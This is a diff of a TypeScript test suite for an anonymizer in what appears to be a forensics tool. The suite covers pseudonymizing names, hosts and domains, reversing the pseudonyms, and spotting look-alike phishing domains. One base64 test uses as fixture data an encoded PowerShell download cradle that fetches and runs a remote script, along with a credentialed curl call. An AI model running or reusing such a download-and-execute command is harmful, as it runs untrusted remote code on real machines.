@@ -3,7 +3,9 @@ import { defaultSettings, getDb, RemnDB, setDb, type Case } from '../../db/schem
 import { restoreCaseBundle, writeCaseBundle } from '../caseBundle'
 import { anonymizeCaseBundle, reidentify, type AnonymizeBundleOptions } from './bundle'
 import { Anonymizer } from './engine'
+import { editDistance, orgNames, punycodeToUnicode, resembles, skeleton } from './lookalike'
 import { compressV6, expandV6, Pseudonymizer } from './pseudonyms'
+import { Reidentifier, StreamReidentifier } from './reverse'
 
 vi.mock('../../state/store', () => ({ toast: vi.fn(), useStore: { getState: () => ({ setCurrentCase: vi.fn(), bumpRules: vi.fn() }) } }))
 
@@ -161,11 +163,13 @@ describe('anonymized case bundle', () => {
     const events = rows.filter((r) => r.table === 'events').map((r) => r.row)
     const e80 = events.find((e) => e.id === 80)
     const user = e80.targetUser as string
-    expect(user).toMatch(/^user-[0-9a-f]{6,}$/)
+    // jdupont beside Jean Dupont: an initial, then the surname's token
+    expect(user).toMatch(/^j--user-[0-9a-f]{6,}$/)
     expect(e80.data.TargetUserName).toBe(user)
     expect(e80.raw).toContain(`>${user}<`)
     const host = (e80.computer as string).split('.')[0]
-    expect(host).toMatch(/^HOST-[0-9A-F]{6,}$/)
+    // what the name says of the machine's job stays: WS-0042 is a workstation still
+    expect(host).toMatch(/^WS-[0-9A-F]{6,}$/)
     expect(e80.raw).toContain(`<Computer>${e80.computer}</Computer>`)
     // NetBIOS domain, DNS domain label and the client's domain label are one token
     expect(e80.targetDomain).toMatch(/^ORG-[0-9A-F]{6,}$/)
@@ -228,7 +232,7 @@ describe('anonymized case bundle', () => {
     const a = await anonymize({ passphrase: 'one long passphrase' })
     const b = await anonymize({ passphrase: 'one long passphrase' })
     const c = await anonymize({ passphrase: 'another passphrase' })
-    const user = (r: { map: { entries: { original: string; pseudonym: string }[] } }) => r.map.entries.find((e) => e.original === 'jdupont')!.pseudonym
+    const user = (r: { map: { entries: { original: string; pseudonym: string }[] } }) => r.map.entries.find((e) => e.original === 'dupont')!.pseudonym
     expect(user(a)).toBe(user(b))
     expect(user(a)).not.toBe(user(c))
     expect(a.map.keyId).toBe(b.map.keyId)
@@ -299,6 +303,223 @@ describe('pseudonyms', () => {
   })
 })
 
+/** A case with two companies, people named three ways, and the domains that imitate it. */
+async function learnt(options: ConstructorParameters<typeof Anonymizer>[1] = {}) {
+  const p = await Pseudonymizer.create(new Uint8Array(32).fill(3))
+  const a = new Anonymizer(p, { keepRuleIds: false, terms: ['Projet Atlas'], ...options })
+  a.learn('case', {
+    name: 'ACME exfiltration',
+    settings: { internalDomains: ['acme-corp.fr', 'acmefr.onmicrosoft.com', 'beta-industries.com'], vipNames: ['Pierre Lefebvre'], internalIps: ['10.20.0.0/16', '203.5.113.0/24'] },
+  })
+  a.learn('events', { computer: 'PAR-DC01.corp.acme-corp.fr', targetUser: 'jdupont', targetDomain: 'ACME', workstation: 'LAPTOP-FIN7', subjectUser: 'adm_jdupont' })
+  a.learn('events', { computer: 'FILESRV01', targetUser: 'svc-backup', userId: 'jean.dupont@acme-corp.fr', displayName: 'Jean Dupont' })
+  a.learn('events', { targetUser: 'hmartin', userId: 'helene.martin@beta-industries.com', displayName: 'Hélène MARTIN' })
+  a.learn('mails', { fromName: 'IT Support', fromAddr: 'it@acrne-corp.fr', fromDomain: 'acrne-corp.fr', to: [{ name: 'Dupont, Jean', addr: 'jean.dupont@acme-corp.fr' }] })
+  a.learn('mails', { fromDomain: 'acme-corp-secure.com', urls: ['https://login.acme-c0rp.fr/x', 'https://аcme-corp.fr/', 'https://xn--cme-corp-06g.fr/'] })
+  a.finish()
+  const back = () => new Reidentifier(p.used.values(), p)
+  return { p, a, back, both: (t: string) => [a.text(t), back().text(a.text(t))] }
+}
+const tail = (token: string) => /[0-9a-f]{6,}$/i.exec(token)![0].toLowerCase()
+
+describe('what names share is kept', () => {
+  it('gives one surname one tail in an account, a mailbox, a display name in any order, and an admin account', async () => {
+    const { a } = await learnt()
+    const out = a.text('ACME\\jdupont|jean.dupont@acme-corp.fr|Jean Dupont|DUPONT Jean|Dupont, Jean|adm_jdupont|JDUPONT|jdupont2')
+    const [nb, mail, d1, d2, d3, adm, upper, numbered] = out.split('|')
+    const surname = tail(nb)
+    expect(nb).toMatch(/^ORG-[0-9A-F]{6}\\j--user-[0-9a-f]{6}$/)
+    expect(mail).toMatch(new RegExp(`^user-[0-9a-f]{6}\\.user-${surname}@org-[0-9a-f]{6}-corp\\.fr$`))
+    const given = /^user-([0-9a-f]{6})\./.exec(mail)![1]
+    expect(d1).toBe(`Name-${given} Name-${surname}`)
+    expect(d2).toBe(`NAME-${surname.toUpperCase()} Name-${given}`)
+    expect(d3).toBe(`Name-${surname}, Name-${given}`)
+    expect(adm).toBe(`adm_j--user-${surname}`)
+    expect(upper).toBe(`J--USER-${surname.toUpperCase()}`)
+    expect(numbered).toBe(`j--user-${surname}--2`)
+    expect(out.toLowerCase()).not.toMatch(/dupont|jean|acme/)
+  })
+
+  it('reads an accented name and its plain spelling as one, and a private address elsewhere', async () => {
+    const { a } = await learnt()
+    const [upn, sam, shown, plain, own] = a.text('helene.martin@beta-industries.com|hmartin|Hélène MARTIN|Helene Martin|martin.helene@gmail.com').split('|')
+    const [given, surname] = [/^user-([0-9a-f]+)\./.exec(upn)![1], /\.user-([0-9a-f]+)@/.exec(upn)![1]]
+    expect(sam).toBe(`h--user-${surname}`)
+    expect(shown).toBe(`Name-${given} NAME-${surname.toUpperCase()}`)
+    expect(plain).toBe(`Name-${given} Name-${surname}`)
+    // her own address at a mail provider: the provider stays, her name does not
+    expect(own).toBe(`user-${surname}.user-${given}@gmail.com`)
+  })
+
+  it('finds the account a known person usually has, though no field holds it', async () => {
+    const { a } = await learnt()
+    const out = a.text('Pierre Lefebvre plefebvre p.lefebvre@acme-corp.fr pierre.lefebvre')
+    const [given, surname] = [/^Name-([0-9a-f]+) /.exec(out)![1], /^Name-[0-9a-f]+ Name-([0-9a-f]+)/.exec(out)![1]]
+    expect(out).toBe(`Name-${given} Name-${surname} p--user-${surname} p.user-${surname}@${a.text('acme-corp.fr')} user-${given}.user-${surname}`)
+  })
+
+  it('gives one company one token across its domains, tenant, NetBIOS name and compound names', async () => {
+    const { a } = await learnt()
+    const org = a.text('ACME').toLowerCase()
+    expect(org).toMatch(/^org-[0-9a-f]{6}$/)
+    const cases: [string, string][] = [
+      ['acme-corp.fr', `${org}-corp.fr`],
+      ['acmefr.onmicrosoft.com', `${org}--fr.onmicrosoft.com`],
+      ['acme.sharepoint.com', `${org}.sharepoint.com`],
+      ['acme-my.sharepoint.com', `${org}-my.sharepoint.com`],
+      ['svc_acme', `svc_${org}`],
+      ['AcmeVPN', `O${org.slice(1)}--VPN`],
+      ['ACME_GPO_Workstations', `${org.toUpperCase()}_GPO_Workstations`],
+      ['acmebackup', `${org}--backup`],
+      ['acme2024', `${org}--2024`],
+      ['acme-corp-secure.com', `${org}-corp-secure.com`],
+      ['jdupont%40acme-corp.fr', `${a.text('jdupont')}%40${org}-corp.fr`],
+    ]
+    for (const [input, expected] of cases) expect(a.text(input), input).toBe(expected)
+    expect(a.text('ws7.corp.acme-corp.fr')).toMatch(new RegExp(`^ws-[0-9a-f]{6}\\.corp\\.${org}-corp\\.fr$`))
+    // another company of the case is another token; a sub-domain of it shows the same one
+    const beta = a.text('BETA').toLowerCase()
+    expect(beta).not.toBe(org)
+    expect(a.text('vpn.beta-industries.com')).toMatch(new RegExp(`^vpn\\.${beta}-org-[0-9a-f]{6}\\.com$`))
+    expect(a.text('BETA\\hmartin')).toBe(`${beta.toUpperCase()}\\${a.text('hmartin')}`)
+  })
+
+  it('leaves a short name inside a common word, counts it, and replaces it when asked', async () => {
+    const p = await Pseudonymizer.create(new Uint8Array(32).fill(5))
+    const make = (options: ConstructorParameters<typeof Anonymizer>[1]) => {
+      const a = new Anonymizer(p, options)
+      a.learn('case', { settings: { internalDomains: ['total.fr'] } })
+      a.finish()
+      return a
+    }
+    const a = make({})
+    expect(a.text('subtotal TotalBytes total.fr TOTAL\\x totalfr')).toMatch(/^subtotal Org-[0-9a-f]{6}--Bytes org-[0-9a-f]{6}\.fr ORG-[0-9A-F]{6}\\x org-[0-9a-f]{6}--fr$/)
+    expect([...a.inside.keys()]).toEqual(['subtotal'])
+    expect(a.leftovers('subtotal').inside).toEqual(['total'])
+    expect(make({ strictNames: true }).text('subtotal')).toMatch(/^sub--org-[0-9a-f]{6}$/)
+    expect(make({ terms: ['total'] }).text('subtotal')).toMatch(/^sub--term-[0-9a-f]{6}$/)
+  })
+
+  it('says of a domain that imitates the organisation what it imitates, and no more', async () => {
+    const { a, both } = await learnt()
+    const org = a.text('acme').toLowerCase()
+    for (const d of ['acrne-corp.fr', 'аcme-corp.fr', 'xn--cme-corp-06g.fr']) {
+      const [out, back] = both(`it@${d}`)
+      expect(out, d).toMatch(new RegExp(`^it@${org}-lookalike-[0-9a-f]{2}(-corp)?\\.fr$`))
+      expect(back).toBe(`it@${d}`)
+    }
+    // three imitations are three names
+    expect(new Set(['acrne', 'аcme'].map((l) => a.text(`${l}-corp.fr`))).size).toBe(2)
+    // the organisation's name written in full in another domain is its token; a domain that is neither stays
+    expect(a.text('https://login.acme-c0rp.fr/x evil.com acne.org')).toBe(`https://login.${org}-c0rp.fr/x evil.com acne.org`)
+  })
+
+  it('keeps what a computer name says of its job and hides the rest', async () => {
+    const { a } = await learnt()
+    expect(a.text('PAR-DC01 FILESRV01 LAPTOP-FIN7 LAPTOP-FIN7$ \\\\FILESRV01\\finance$')).toMatch(
+      /^DC-([0-9A-F]{6}) FILE-SRV-([0-9A-F]{6}) LAPTOP-([0-9A-F]{6}) LAPTOP-\3\$ \\\\FILE-SRV-\2\\finance\$$/,
+    )
+  })
+
+  it('replaces telephone numbers, IBANs and the organisation own internet range, and reads each back', async () => {
+    const { both, a } = await learnt()
+    const [out, back] = both('+33 1 23 45 67 89 / 01 23 45 67 89 / FR76 3000 6000 0112 3456 7890 189 / 203.5.113.7 / 8.8.8.8 / 2026-11-03 14:22:01 / 10.0.19041.1234')
+    const parts = out.split(' / ')
+    expect(parts[0]).toMatch(/^\+33 1 \d\d \d\d \d\d \d\d$/)
+    expect(parts[0]).not.toBe('+33 1 23 45 67 89')
+    expect(parts[1]).toBe(`01 ${parts[0].slice(6)}`)
+    expect(parts[2]).toMatch(/^FR\d\d \d{4} \d{4} \d{4} \d{4} \d{4} \d{3}$/)
+    expect(parts[2]).not.toContain('3000 6000')
+    expect(parts[3]).toMatch(/^198\.1[89]\./)
+    expect(parts.slice(4)).toEqual(['8.8.8.8', '2026-11-03 14:22:01', '10.0.19041.1234'])
+    expect(back).toContain('+33 1 23 45 67 89 / 01 23 45 67 89 / FR76 3000 6000 0112 3456 7890 189 / 203.5.113.7')
+    // letters and digits that are not an IBAN are not taken for one
+    expect(a.text('WS01 FILE DATA 1234')).toBe('WS01 FILE DATA 1234')
+  })
+
+  it('rewrites text held in base64 and encodes it again', async () => {
+    const { both } = await learnt()
+    const utf16 = (t: string) => btoa(String.fromCharCode(...[...t].flatMap((c) => [c.charCodeAt(0) & 0xff, c.charCodeAt(0) >> 8])))
+    const command = 'IEX (New-Object Net.WebClient).DownloadString("http://PAR-DC01.corp.acme-corp.fr/a.ps1") # jdupont'
+    const [out, back] = both(`powershell -enc ${utf16(command)} ; echo ${btoa('curl -u jdupont:x https://acme-corp.fr/api')}`)
+    const blobs = out.match(/[A-Za-z0-9+/]{24,}={0,2}/g)!
+    const wide = new TextDecoder('utf-16le').decode(Uint8Array.from(atob(blobs[0]), (c) => c.charCodeAt(0)))
+    expect(wide).toMatch(/^IEX \(New-Object Net\.WebClient\)\.DownloadString\("http:\/\/DC-[0-9A-F]{6}\.corp\.org-[0-9a-f]{6}-corp\.fr\/a\.ps1"\) # j--user-[0-9a-f]{6}$/)
+    expect(atob(blobs[1])).toMatch(/^curl -u j--user-[0-9a-f]{6}:x https:\/\/org-[0-9a-f]{6}-corp\.fr\/api$/)
+    expect(back).toBe(`powershell -enc ${utf16(command)} ; echo ${btoa('curl -u jdupont:x https://acme-corp.fr/api')}`)
+    // a hash, a path and binary are left as they are
+    const kept =
+      'e3b0c44298fc1c149afbf4c8996fb92427ae41e4649b934ca495991b7852b855 /usr/local/share/applications/defaults ' + btoa(String.fromCharCode(...Array.from({ length: 40 }, (_, i) => (i * 37) % 256)))
+    expect(both(kept)[0]).toBe(kept)
+  })
+})
+
+describe('reading pseudonyms back', () => {
+  it('returns every text to what it was', async () => {
+    const { both } = await learnt()
+    for (const t of [
+      'ACME\\jdupont logged on to PAR-DC01 from 10.20.30.41 (jean.dupont@acme-corp.fr, Jean Dupont; DUPONT Jean; Dupont, Jean)',
+      'adm_jdupont jdupont2 JDUPONT svc-backup svc_acme AcmeVPN acmefr.onmicrosoft.com acme.sharepoint.com ACME_GPO_Workstations subtotal acmebackup',
+      'mail from it@acrne-corp.fr https://login.acme-c0rp.fr/x https://аcme-corp.fr/ acme-corp-secure.com evil.com paris.acme-corp.fr ws7.corp.acme-corp.fr',
+      'C:\\Users\\jdupont.ACME\\Desktop\\Projet Atlas\\notes.txt \\\\FILESRV01\\finance$ LAPTOP-FIN7$ CN=Jean Dupont,OU=Paris,DC=corp,DC=acme-corp,DC=fr',
+      'S-1-5-21-1004336348-1177238915-682003330-1107 00:1A:2B:3C:4D:5E fe80::1c2b:3a4d:5e6f:7081 --acme-corp net use --user jdupont',
+    ])
+      expect(both(t)[1]).toBe(t)
+  })
+
+  it('reads back what a reader built from pseudonyms: a subnet, a SID with another RID, a new address of a known company', async () => {
+    const { a, back } = await learnt()
+    const ip = a.text('10.20.30.41')
+    const sid = a.text('S-1-5-21-1004336348-1177238915-682003330-1107')
+    const org = a.text('acme')
+    a.text('jdupont')
+    const r = back()
+    expect(r.text(`${ip.split('.').slice(0, 3).join('.')}.0/24`)).toBe('10.20.30.0/24')
+    expect(r.text(ip.replace(/\d+$/, (d) => String(Number(d) === 254 ? 1 : Number(d) + 1)))).toMatch(/^10\.20\.30\.\d+$/)
+    expect(r.text(sid.replace(/-1107$/, '-500'))).toBe('S-1-5-21-1004336348-1177238915-682003330-500')
+    expect(r.text(`nobody@${org}-corp.fr and ${org.toUpperCase()}\\x and regex ${org}-corp\\.fr`)).toBe('nobody@acme-corp.fr and ACME\\x and regex acme-corp\\.fr')
+    expect(r.value({ filter: { user: a.text('jdupont'), [a.text('jdupont')]: [ip] } })).toEqual({ filter: { user: 'jdupont', jdupont: ['10.20.30.41'] } })
+  })
+
+  it('reads a text back as it arrives, whatever the pieces', async () => {
+    const { a, back } = await learnt()
+    const real = 'The account jdupont (Jean Dupont) on PAR-DC01 called +33 1 23 45 67 89 then acmefr.onmicrosoft.com.\nNext: 10.20.30.41 and it@acrne-corp.fr'
+    const sent = a.text(real)
+    for (const size of [1, 2, 3, 5, 7, 11, 64]) {
+      const s = new StreamReidentifier(back())
+      let out = ''
+      for (let i = 0; i < sent.length; i += size) out += s.push(sent.slice(i, i + size))
+      expect(out + s.flush(), `pieces of ${size}`).toBe(real)
+    }
+  })
+})
+
+describe('names that imitate', () => {
+  it('reads look-alike characters as the letters they imitate', () => {
+    expect(skeleton('acrne')).toBe(skeleton('acme'))
+    expect(skeleton('аcme')).toBe(skeleton('acme'))
+    expect(skeleton('paypa1')).toBe(skeleton('paypal'))
+    expect(skeleton('rnicrosoft')).toBe(skeleton('microsoft'))
+    expect(punycodeToUnicode('xn--mnchen-3ya')).toBe('münchen')
+    expect(punycodeToUnicode('xn--cme-corp-06g')).toBe('аcme-corp')
+    expect(punycodeToUnicode('plain')).toBe('plain')
+    expect(editDistance('dupont', 'dupotn', 1)).toBe(1)
+    expect(editDistance('dupont', 'martin', 2)).toBe(3)
+  })
+
+  it('takes one slip for an imitation only from five letters, and never the name itself', () => {
+    const org = orgNames(['acme', 'contoso', 'northwindtraders'])
+    expect(resembles('acme', org)).toBeNull()
+    expect(resembles('acne', org)).toBeNull()
+    expect(resembles('acrne', org)).toBe('acme')
+    expect(resembles('contosso', org)).toBe('contoso')
+    expect(resembles('comtoso', org)).toBe('contoso')
+    expect(resembles('northwindtradres', org)).toBe('northwindtraders')
+    expect(resembles('nortwindtradrs', org)).toBe('northwindtraders')
+    expect(resembles('fabrikam', org)).toBeNull()
+  })
+})
+
 describe('hostile text', () => {
   // the scanner is built at run time from the names a case holds (test/regexTiming.test.ts lists it as timed here)
   const N = 100_000
@@ -326,6 +547,20 @@ describe('hostile text', () => {
     'Jean Dupont '.repeat(N / 12),
     '00:1a:'.repeat(N / 6),
     '{6f1e3a2b-'.repeat(N / 10),
+    '+33 1 '.repeat(N / 6),
+    '01 23 '.repeat(N / 6),
+    '+1.'.repeat(N / 3),
+    'FR76 3000 '.repeat(N / 10),
+    'fr76'.repeat(N / 4),
+    'acme'.repeat(N / 4),
+    'xacme'.repeat(N / 5),
+    'jdupont2'.repeat(N / 8),
+    'user-abcdef--'.repeat(N / 13),
+    '-'.repeat(N),
+    'QUJD'.repeat(N / 4),
+    'a%40'.repeat(N / 4),
+    'www.acrne.'.repeat(N / 10),
+    'xn--'.repeat(N / 4),
   ]
   it.each(runs.map((r) => [r.slice(0, 12), r]))('rewrites %s… in linear time', async (_, run) => {
     const p = await Pseudonymizer.create(new Uint8Array(32))
@@ -341,7 +576,20 @@ describe('hostile text', () => {
     a.text(run)
     expect(performance.now() - t).toBeLessThan(400)
     t = performance.now()
+    a.leftovers(run, true)
+    expect(performance.now() - t).toBeLessThan(400)
+    t = performance.now()
     reidentify(run, { entries: [{ type: 'user', original: 'x', pseudonym: 'user-abcdef' }] })
+    expect(performance.now() - t).toBeLessThan(400)
+    // with the key at hand, addresses and SIDs are computed back as well
+    const r = new Reidentifier(p.used.values(), p)
+    t = performance.now()
+    r.text(run)
+    expect(performance.now() - t).toBeLessThan(400)
+    const s = new StreamReidentifier(r)
+    t = performance.now()
+    for (let i = 0; i < run.length; i += 20_000) s.push(run.slice(i, i + 20_000))
+    s.flush()
     expect(performance.now() - t).toBeLessThan(400)
   })
 })
